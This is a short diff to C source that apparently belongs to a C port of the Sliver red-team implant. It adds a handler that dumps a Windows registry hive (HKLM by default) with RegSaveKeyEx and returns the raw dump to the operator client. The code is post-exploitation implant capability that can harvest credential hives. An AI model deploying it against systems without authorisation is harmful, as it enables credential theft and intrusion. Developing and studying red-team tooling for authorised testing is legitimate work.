@@ -11,6 +11,7 @@
 #include "sliver/registry.h"
 
 #include <stdio.h>
+#include <stdlib.h>
 #include <string.h>
 
 int handle_reg_read(const sliver_envelope_t *req, sliver_buf_t *out) {
@@ -113,4 +114,31 @@ int handle_reg_values(const sliver_envelope_t *req, sliver_buf_t *out) {
     n = 0;
   }
   return sliver_reg_names_encode(out, names, n, err);
+}
+
+/* read-hive joined the neutral set in step 8: the platform layer answers unsupported on
+ * POSIX, so the routing table no longer needs a conditional for it. */
+int handle_reg_read_hive(const sliver_envelope_t *req, sliver_buf_t *out) {
+  char root[64];
+  char requested[256];
+  uint8_t *data = NULL;
+  size_t len = 0;
+  int rc;
+
+  if (sliver_reg_hive_req_decode(req->data, req->data_len, root, sizeof(root), requested,
+                                 sizeof(requested)) != 0) {
+    return -1;
+  }
+  rc = sliver_reg_read_hive(root[0] != 0 ? root : "HKLM", requested, &data, &len);
+  if (rc != 0) {
+    return sliver_reg_hive_encode(out, NULL, 0, NULL,
+                                  "read-hive: RegSaveKeyEx failed (needs SeBackupPrivilege)");
+  }
+  /* Encoder "" tells the operator client the payload is a bare hive dump
+   * (client/command/registry/reg-read.go treats "raw" as an unknown encoder and
+   * throws the data away; the Go implant sends "gzip"). */
+  rc = sliver_reg_hive_encode(out, data, len, "", NULL);
+  free(data);
+  LOG_DEBUG("rpc: read-hive %s -> %u bytes", root, (unsigned)len);
+  return rc;
 }
